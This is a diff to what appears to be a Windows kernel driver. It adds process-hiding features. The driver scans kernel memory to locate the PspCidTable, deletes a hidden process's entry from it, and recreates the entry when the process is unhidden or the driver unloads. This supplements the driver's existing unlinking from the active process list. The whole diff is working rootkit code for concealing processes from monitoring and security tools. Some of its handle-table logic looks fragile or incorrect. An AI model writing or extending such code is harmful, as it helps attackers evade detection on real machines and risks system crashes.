@@ -142,6 +142,124 @@ static BOOLEAN ValidateLinksOffset(ULONG Offset)
 	return true;
 }
 
+extern "C" PVOID NTAPI RtlPcToFileHeader(PVOID PcValue, PVOID* BaseOfImage);
+extern "C" PHANDLE_TABLE_ENTRY NTAPI ExMapHandleToPointer(PHANDLE_TABLE HandleTable, HANDLE Handle);
+extern "C" VOID NTAPI ExUnlockHandleTableEntry(PHANDLE_TABLE HandleTable, PHANDLE_TABLE_ENTRY HandleTableEntry);
+extern "C" BOOLEAN NTAPI ExDestroyHandle(PHANDLE_TABLE HandleTable, PHANDLE_TABLE_ENTRY HandleTableEntry, PVOID Object);
+extern "C" EXHANDLE NTAPI ExCreateHandle(PHANDLE_TABLE HandleTable, PHANDLE_TABLE_ENTRY HandleTableEntry);
+
+static PVOID g_PspCidTable = nullptr;
+
+static PVOID FindPspCidTable()
+{
+	UNICODE_STRING routineName = RTL_CONSTANT_STRING(L"PsGetProcessId");
+	PVOID routine = ::MmGetSystemRoutineAddress(&routineName);
+	PVOID base = nullptr;
+	PIMAGE_NT_HEADERS ntHeaders;
+	PEPROCESS systemProcess = nullptr;
+	ULONG_PTR* slot;
+	ULONG_PTR end;
+	PVOID table = nullptr;
+
+	if (routine == nullptr)
+		return nullptr;
+
+	if (::RtlPcToFileHeader(routine, &base) == nullptr || base == nullptr)
+		return nullptr;
+
+	ntHeaders = ::RtlImageNtHeader(base);
+
+	if (ntHeaders == nullptr)
+		return nullptr;
+
+	if (!NT_SUCCESS(::PsLookupProcessByProcessId((HANDLE)4, &systemProcess)))
+		return nullptr;
+
+	slot = (ULONG_PTR*)base;
+	end = (ULONG_PTR)base + ntHeaders->OptionalHeader.SizeOfImage;
+
+	for (; (ULONG_PTR)slot < end; slot++)
+	{
+		PVOID candidate;
+		PHANDLE_TABLE_ENTRY entry;
+
+		__try
+		{
+			candidate = (PVOID)*slot;
+		}
+		__except (EXCEPTION_EXECUTE_HANDLER)
+		{
+			continue;
+		}
+
+		if (candidate == nullptr || ((ULONG_PTR)candidate & 0x7) != 0)
+			continue;
+
+		if ((ULONG_PTR)candidate < 0xFFFF800000000000ull)
+			continue;
+
+		__try
+		{
+			if ((*(ULONG_PTR*)candidate & 0x3) != 1)
+				continue;
+		}
+		__except (EXCEPTION_EXECUTE_HANDLER)
+		{
+			continue;
+		}
+
+		entry = ::ExMapHandleToPointer((PHANDLE_TABLE)candidate, (HANDLE)4);
+
+		if (entry == nullptr)
+			continue;
+
+		if ((PVOID)((ULONG_PTR)entry->Object & ~(ULONG_PTR)0x7) == systemProcess)
+			table = candidate;
+
+		::ExUnlockHandleTableEntry((PHANDLE_TABLE)candidate, entry);
+
+		if (table != nullptr)
+			break;
+	}
+
+	::ObDereferenceObject(systemProcess);
+
+	return table;
+}
+
+static BOOLEAN RemoveCidEntry(ULONG Pid)
+{
+	PHANDLE_TABLE_ENTRY entry;
+	BOOLEAN removed;
+
+	if (g_PspCidTable == nullptr)
+		return false;
+
+	entry = ::ExMapHandleToPointer((PHANDLE_TABLE)g_PspCidTable, (HANDLE)(ULONG_PTR)Pid);
+
+	if (entry == nullptr)
+		return false;
+
+	removed = ::ExDestroyHandle((PHANDLE_TABLE)g_PspCidTable, entry, nullptr);
+	::ExUnlockHandleTableEntry((PHANDLE_TABLE)g_PspCidTable, entry);
+
+	return removed;
+}
+
+static VOID RestoreCidEntry(PEPROCESS Process)
+{
+	HANDLE_TABLE_ENTRY entry;
+
+	if (g_PspCidTable == nullptr || Process == nullptr)
+		return;
+
+	::RtlZeroMemory(&entry, sizeof(entry));
+	entry.Object = Process;
+	entry.GrantedAccess = 0x1FFFFF;
+
+	::ExCreateHandle((PHANDLE_TABLE)g_PspCidTable, &entry);
+}
+
 static BOOLEAN ResolveProcessOffsets()
 {
 	PEPROCESS self = ::PsGetCurrentProcess();
@@ -228,6 +346,7 @@ static VOID NTAPI ProcessNotifyRoutine(HANDLE ParentId, HANDLE ProcessId, BOOLEA
 	KIRQL irql;
 	ULONG i, pid = (ULONG)(ULONG_PTR)ProcessId;
 	PEPROCESS process = nullptr;
+	BOOLEAN bHidden = false;
 
 	UNREFERENCED_PARAMETER(ParentId);
 
@@ -243,7 +362,10 @@ static VOID NTAPI ProcessNotifyRoutine(HANDLE ParentId, HANDLE ProcessId, BOOLEA
 			process = g_ProcessEntries[i].Process;
 
 			if (g_ProcessEntries[i].Hidden)
+			{
 				RelinkProcessEntry(&g_ProcessEntries[i]);
+				bHidden = true;
+			}
 
 			g_ProcessEntries[i].Pid = 0;
 			g_ProcessEntries[i].Process = nullptr;
@@ -254,6 +376,9 @@ static VOID NTAPI ProcessNotifyRoutine(HANDLE ParentId, HANDLE ProcessId, BOOLEA
 	}
 
 	KeReleaseSpinLock(&g_ProcessLock, irql);
+
+	if (bHidden)
+		RestoreCidEntry(process);
 
 	if (process)
 		::ObDereferenceObject(process);
@@ -284,6 +409,7 @@ static NTSTATUS SetProcessState(ULONG Pid, BOOLEAN Hide)
 	NTSTATUS ntstatus;
 	PEPROCESS process = nullptr;
 	PPROCESS_ENTRY entry;
+	BOOLEAN bUnlinked = false;
 
 	ntstatus = ::PsLookupProcessByProcessId((HANDLE)(ULONG_PTR)Pid, &process);
 
@@ -313,9 +439,15 @@ static NTSTATUS SetProcessState(ULONG Pid, BOOLEAN Hide)
 	entry->Protected = true;
 
 	if (Hide && !entry->Hidden)
+	{
 		UnlinkProcessEntry(entry);
+		bUnlinked = true;
+	}
 
 	KeReleaseSpinLock(&g_ProcessLock, irql);
+
+	if (bUnlinked)
+		RemoveCidEntry(Pid);
 
 	return STATUS_SUCCESS;
 }
@@ -324,6 +456,7 @@ static NTSTATUS RemoveProcessEntry(ULONG Index)
 {
 	KIRQL irql;
 	PEPROCESS process;
+	BOOLEAN bHidden = false;
 
 	if (Index >= MAX_PROCESS_ENTRIES)
 		return STATUS_INVALID_PARAMETER;
@@ -339,7 +472,10 @@ static NTSTATUS RemoveProcessEntry(ULONG Index)
 	process = g_ProcessEntries[Index].Process;
 
 	if (g_ProcessEntries[Index].Hidden)
+	{
 		RelinkProcessEntry(&g_ProcessEntries[Index]);
+		bHidden = true;
+	}
 
 	g_ProcessEntries[Index].Pid = 0;
 	g_ProcessEntries[Index].Process = nullptr;
@@ -347,6 +483,9 @@ static NTSTATUS RemoveProcessEntry(ULONG Index)
 	g_ProcessEntries[Index].Protected = false;
 
 	KeReleaseSpinLock(&g_ProcessLock, irql);
+
+	if (bHidden)
+		RestoreCidEntry(process);
 
 	if (process)
 		::ObDereferenceObject(process);
@@ -407,8 +546,12 @@ static NTSTATUS InitProcessState()
 	g_ActiveProcessLinksOffset = 0;
 	g_UniqueProcessIdOffset = 0;
 	g_PsActiveProcessHead = nullptr;
+	g_PspCidTable = nullptr;
 
 	DbgLog(L"p0_enter", 0);
+
+	g_PspCidTable = FindPspCidTable();
+	    DbgLog(L"p6_cid", (ULONG_PTR)g_PspCidTable);
 
 	KeInitializeSpinLock(&g_ProcessLock);
 	::RtlZeroMemory(g_ProcessEntries, sizeof(g_ProcessEntries));
@@ -449,7 +592,8 @@ static NTSTATUS InitProcessState()
 static VOID TeardownProcessState()
 {
 	KIRQL irql;
-	ULONG i;
+	ULONG i, count = 0;
+	PEPROCESS toRestore[MAX_PROCESS_ENTRIES];
 
 	if (g_ObRegistration)
 	{
@@ -470,17 +614,34 @@ static VOID TeardownProcessState()
 		PEPROCESS process = g_ProcessEntries[i].Process;
 
 		if (g_ProcessEntries[i].Pid != 0 && g_ProcessEntries[i].Hidden)
+		{
 			RelinkProcessEntry(&g_ProcessEntries[i]);
+
+			if (process != nullptr)
+			{
+				toRestore[count++] = process;
+				process = nullptr;
+			}
+		}
 
 		g_ProcessEntries[i].Pid = 0;
 		g_ProcessEntries[i].Process = nullptr;
 		g_ProcessEntries[i].Hidden = false;
 		g_ProcessEntries[i].Protected = false;
 
-		if (process)
+		if (process != nullptr)
 			::ObDereferenceObject(process);
 	}
-	::KeReleaseSpinLock(&g_ProcessLock, irql);
+
+	KeReleaseSpinLock(&g_ProcessLock, irql);
+
+	for (i = 0; i < count; i++)
+	{
+		RestoreCidEntry(toRestore[i]);
+		::ObDereferenceObject(toRestore[i]);
+	}
+
+	g_PspCidTable = nullptr;
 }
 
 static NTSTATUS HandleProcessIoctl(ULONG Code, PIRP Irp)
